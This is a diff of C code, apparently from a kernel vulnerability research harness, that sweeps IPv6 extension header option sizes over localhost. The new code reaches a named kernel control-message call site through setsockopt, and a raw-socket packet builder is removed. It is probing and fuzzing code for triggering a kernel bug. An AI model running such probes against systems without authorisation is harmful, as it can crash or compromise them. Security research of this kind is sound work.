@@ -463,18 +463,16 @@ static void ave_recon(void)
 #define IPV6_RECVRTHDR   62
 #define IPV6_RECVDSTOPTS 63
 #endif
+#ifndef IPV6_HOPOPTS
+#define IPV6_HOPOPTS 54
+#define IPV6_RTHDR   57
+#define IPV6_DSTOPTS 59
+#endif
 
 static void ipv6_send_raw(const uint8_t *pkt, size_t len)
 {
-    int tx = socket(AF_INET6, SOCK_RAW, IPPROTO_RAW);
-    if (tx < 0) { printf("[i] ipv6: raw socket failed errno=%d\n", errno); return; }
-    struct sockaddr_in6 dst = {0};
-    dst.sin6_family = AF_INET6;
-    dst.sin6_port = 0;
-    inet_pton(AF_INET6, "::1", &dst.sin6_addr);
-    ssize_t r = sendto(tx, pkt, len, 0, (struct sockaddr *)&dst, sizeof(dst));
-    printf("[i] ipv6: sendto len=%zu -> %zd errno=%d\n", len, r, errno);
-    close(tx);
+    (void)pkt; (void)len;
+    printf("[i] ipv6: raw socket path removed (EPERM)\n");
 }
 
 static void ipv6_recon(void)
@@ -502,52 +500,56 @@ static void ipv6_recon(void)
     mh.msg_iov = &iov; mh.msg_iovlen = 1;
     mh.msg_control = cbuf; mh.msg_controllen = sizeof(cbuf);
 
-    // ext header types: 0=HBH, 43=Routing, 60=DestOpts, 44=Fragment
-    static const uint8_t types[] = {0, 43, 60, 44};
-    // len byte sweep: total ext hdr size = (len+1)*8, len in 0..255
-    static const uint8_t lens[] = {0,1,2,4,8,16,32,64,100,200,255};
+    // OUTPUT path: setsockopt ext-header options on UDP socket; kernel
+    // builds ext headers in ip6_output -> sbcreatecontrol_mbuf call site.
+    // opt values: 54=HOPOPTS, 57=RTHDR, 59=DSTOPTS
+    static const int opttypes[] = {IPV6_HOPOPTS, IPV6_RTHDR, IPV6_DSTOPTS};
+    static const char *optnames[] = {"hopopts", "rthdr", "dstopts"};
+    // ext header total must be multiple of 8; option data len varies.
+    static const int optlens[] = {6, 14, 30, 62, 126, 254, 510, 1022, 2046};
 
-    uint8_t pkt[4096];
-    for (unsigned t = 0; t < sizeof(types); t++) {
-        for (unsigned l = 0; l < sizeof(lens); l++) {
-            memset(pkt, 0, sizeof(pkt));
-            uint8_t *p = pkt;
-            p[0] = 0x60;
-            // payload length = ext( (lens[l]+1)*8 ) + udp(8) + data(4)
-            uint32_t extlen = (uint32_t)(lens[l] + 1) * 8;
-            uint16_t paylen = (uint16_t)(extlen + 8 + 4);
-            p[4] = paylen >> 8; p[5] = paylen & 0xff;
-            p[6] = types[t];       // next header = ext type
-            p[7] = 64;
-            inet_pton(AF_INET6, "::1", p + 8);
-            inet_pton(AF_INET6, "::1", p + 24);
-            p += 40;
-            // ext header: [next=17 UDP][len][pad/options...]
-            p[0] = 17;             // next = UDP
-            p[1] = lens[l];        // hdr ext len -> total (len+1)*8
-            // fill rest with PadN-ish pattern (type 1 = PadN)
-            for (uint32_t i = 2; i < extlen; i++) p[i] = (i % 250) + 1;
-            p += extlen;
-            // minimal UDP header dst port
-            uint16_t *up = (uint16_t *)p;
-            up[0] = htons(port); up[1] = htons(port);
-            up[2] = htons(4);      // len
-            up[3] = 0;             // csum (v4-style ok? may need real csum)
-            p += 8;
-            memset(p, 'A', 4);
-            size_t plen = (p + 4) - pkt;
-            ipv6_send_raw(pkt, plen);
-            // drain rx nonblocking-ish
+    int tx = socket(AF_INET6, SOCK_DGRAM, 0);
+    if (tx < 0) { printf("[i] ipv6: tx socket errno=%d\n", errno); close(rx); return; }
+
+    uint8_t optbuf[2100];
+    uint8_t payload[16];
+    memset(payload, 'B', sizeof(payload));
+    struct sockaddr_in6 dst = {0};
+    dst.sin6_family = AF_INET6;
+    dst.sin6_port = htons(port);
+    inet_pton(AF_INET6, "::1", &dst.sin6_addr);
+
+    for (unsigned t = 0; t < 3; t++) {
+        for (unsigned l = 0; l < sizeof(optlens)/sizeof(optlens[0]); l++) {
+            memset(optbuf, 0x41, sizeof(optbuf));
+            // option area: PadN TLV (type=1,len=N,data) fills buffer so
+            // kernel-side option parsing sees well-formed-ish content
+            int ol = optlens[l];
+            optbuf[0] = 1; optbuf[1] = ol - 2; // PadN covering rest
+            for (int i = 2; i < ol && i < (int)sizeof(optbuf); i++) optbuf[i] = 0x42;
+            int sr = setsockopt(tx, IPPROTO_IPV6, opttypes[t], optbuf, ol);
+            int se = errno;
+            ssize_t sr2 = -1; int se2 = 0;
+            if (sr == 0) {
+                sr2 = sendto(tx, payload, sizeof(payload), 0,
+                             (struct sockaddr *)&dst, sizeof(dst));
+                se2 = errno;
+            }
+            printf("[i] ipv6: %s optlen=%d set=%d/%d send=%zd/%d\n",
+                   optnames[t], ol, sr, se, sr2, se2);
+            // drain rx
             struct timeval tv = {0, 20000};
             setsockopt(rx, SOL_SOCKET, SO_RCVTIMEO, &tv, sizeof(tv));
-            ssize_t rr = recvmsg(rx, &mh, MSG_DONTWAIT);
-            if (rr > 0) {
-                printf("[i] ipv6: rx got %zd bytes controllen=%u\n",
+            ssize_t rr;
+            while ((rr = recvmsg(rx, &mh, MSG_DONTWAIT)) > 0) {
+                printf("[i] ipv6: rx got %zd controllen=%u\n",
                        rr, (unsigned)mh.msg_controllen);
+                mh.msg_controllen = sizeof(cbuf);
             }
         }
     }
     printf("[i] ipv6: sweep done\n");
+    close(tx);
     close(rx);
 }
 
